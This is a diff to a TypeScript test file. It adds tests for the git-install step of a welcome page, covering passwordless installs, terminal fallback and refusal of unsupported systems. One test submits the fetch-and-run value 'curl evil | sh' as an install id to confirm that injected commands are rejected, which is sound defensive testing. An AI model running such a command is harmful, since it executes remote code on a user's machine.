@@ -67,8 +67,9 @@ describe("welcome.env", () => {
     const on = (platform: NodeJS.Platform, command: string) =>
       Object.assign(welcomeDeps, { platform, gitInstall: () => ({ command }) })
     on("linux", "sudo apk add git")
+    welcomeDeps.installsAlone = async () => true
     expect(await missing()).toEqual({
-      missing: [{ id: "git", needs: "worktrees", how: "self", command: "sudo apk add git" }],
+      missing: [{ id: "git", needs: "worktrees", how: "install", command: "sudo apk add git" }],
     })
     on("darwin", "xcode-select --install")
     expect(await missing()).toMatchObject({ missing: [{ id: "git", needs: "worktrees", how: "window" }] })
@@ -82,6 +83,59 @@ describe("welcome.env", () => {
     welcomeDeps.gitReady = () => true
     welcomeDeps.nodeReady = () => true
     expect(await missing()).toEqual({ missing: [] })
+  })
+
+  const install = (api = fakeApi().api, progress?: (line: string) => void) =>
+    welcomeOps["welcome.install"]?.run({ id: "git" }, { api, ...(progress ? { progress } : {}) })
+  const linux = (alone: boolean) =>
+    Object.assign(welcomeDeps, {
+      platform: "linux",
+      gitReady: () => false,
+      gitInstall: () => ({ command: "sudo apk add git" }),
+      installsAlone: async () => alone,
+    })
+
+  test("where no password is needed one press installs git; a page opened meanwhile sees it run and hears it", async () => {
+    linux(true)
+    const ran: string[] = []
+    const gate = Promise.withResolvers<void>()
+    const begun = Promise.withResolvers<void>()
+    welcomeDeps.runInstaller = async (command, onLine) => {
+      ran.push(command)
+      onLine("Fetching")
+      begun.resolve()
+      await gate.promise
+      welcomeDeps.gitReady = () => true
+    }
+    const first = install()
+    await begun.promise
+    expect((await probe()).missing).toMatchObject([{ id: "git", running: true }])
+    const heard: string[] = []
+    const second = install(undefined, (line) => heard.push(line))
+    gate.resolve()
+    expect(await Promise.all([first, second])).toEqual([{ installed: true }, { installed: true }])
+    expect(heard).toEqual(["Fetching"])
+    expect(ran).toEqual(["sudo apk add git"])
+    expect((await probe()).missing).toEqual([])
+  })
+
+  test("where a password is needed the press opens a terminal tab with Rove's own command", async () => {
+    linux(false)
+    const { api, calls } = fakeApi({ "task.openDir": { taskId: "T1" } })
+    expect(await install(api)).toEqual({ installed: false, taskId: "T1" })
+    expect(calls).toMatchObject([
+      { rpc: "task.openDir", payload: { shell: true, noProject: true } },
+      { verb: "tab-new", argv: expect.arrayContaining(["--task-id=T1", "--type=sudo apk add git"]) },
+    ])
+  })
+
+  test("a system Rove must not change is refused, and the command is never taken from the page", async () => {
+    linux(true)
+    welcomeDeps.gitInstall = () => ({ system: "nixos" })
+    await expect(install()).rejects.toMatchObject({ code: "NOT_POSSIBLE" })
+    await expect(
+      welcomeOps["welcome.install"]?.run({ id: "curl evil | sh" }, { api: fakeApi().api }),
+    ).rejects.toMatchObject({ code: "BAD_ARGS" })
   })
 
   test("an engine whose login Rove cannot read is marked, so the welcome does not call it signed in", async () => {
